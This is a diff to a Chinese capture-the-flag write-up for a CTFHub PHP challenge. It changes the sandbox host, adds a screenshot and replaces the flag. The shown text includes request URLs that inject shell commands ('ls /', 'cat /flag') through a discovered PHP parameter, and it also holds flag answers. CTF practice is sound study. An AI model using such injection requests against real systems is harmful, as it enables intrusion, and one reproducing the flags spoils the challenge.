@@ -45,7 +45,7 @@ var_dump($arr);
 1. 下载并解开源码包
 
     ```
-    curl.exe -o www.tar.gz "http://challenge-0a89b0c6c77fa405.sandbox.ctfhub.com:10800/www.tar.gz"
+    curl.exe -o www.tar.gz "http://challenge-331bf104e158856c.sandbox.ctfhub.com:10800/www.tar.gz"
     tar -xzf www.tar.gz
     ```
 
@@ -79,7 +79,7 @@ var_dump($arr);
     ```python
     import os, re, requests
 
-    url = "http://challenge-0a89b0c6c77fa405.sandbox.ctfhub.com:10800/"
+    url = "http://challenge-331bf104e158856c.sandbox.ctfhub.com:10800/"
     ptn  = re.compile(br"\$_GET\['(\w+)'\]")
     ptn1 = re.compile(br">>> (\w+) !!!")
 
@@ -99,7 +99,7 @@ var_dump($arr);
     跑出来文件名是 xk0SzyKwfzw.php，参数是 Efa5BVG。
 
     ```
-    http://challenge-0a89b0c6c77fa405.sandbox.ctfhub.com:10800/xk0SzyKwfzw.php?Efa5BVG=ls%20/
+    http://challenge-331bf104e158856c.sandbox.ctfhub.com:10800/xk0SzyKwfzw.php?Efa5BVG=ls%20/
     ```
 
     响应里夹着目录列表：
@@ -116,16 +116,18 @@ var_dump($arr);
 5. 读 flag
 
     ```
-    http://challenge-0a89b0c6c77fa405.sandbox.ctfhub.com:10800/xk0SzyKwfzw.php?Efa5BVG=cat%20/flag
+    http://challenge-331bf104e158856c.sandbox.ctfhub.com:10800/xk0SzyKwfzw.php?Efa5BVG=cat%20/flag
     ```
 
     响应前后是大量 var_dump 干扰，中间夹着一行：
 
     ```
-    ctfhub{6ee5e46ea6f62519b9638455}
+    ctfhub{e100851ad2dc1c843dde9b4a}
     ```
 
-    得到 ctfhub{6ee5e46ea6f62519b9638455}，获得flag
+    ![cat /flag 的回显](Ch-ph-wp46-2.jpg)
+
+    得到 ctfhub{e100851ad2dc1c843dde9b4a}，获得flag
 
 ### Payload
 
@@ -137,6 +139,6 @@ var_dump($arr);
 
 ### flag
 
-ctfhub{6ee5e46ea6f62519b9638455}
+ctfhub{e100851ad2dc1c843dde9b4a}
 
 ### 总结&反思
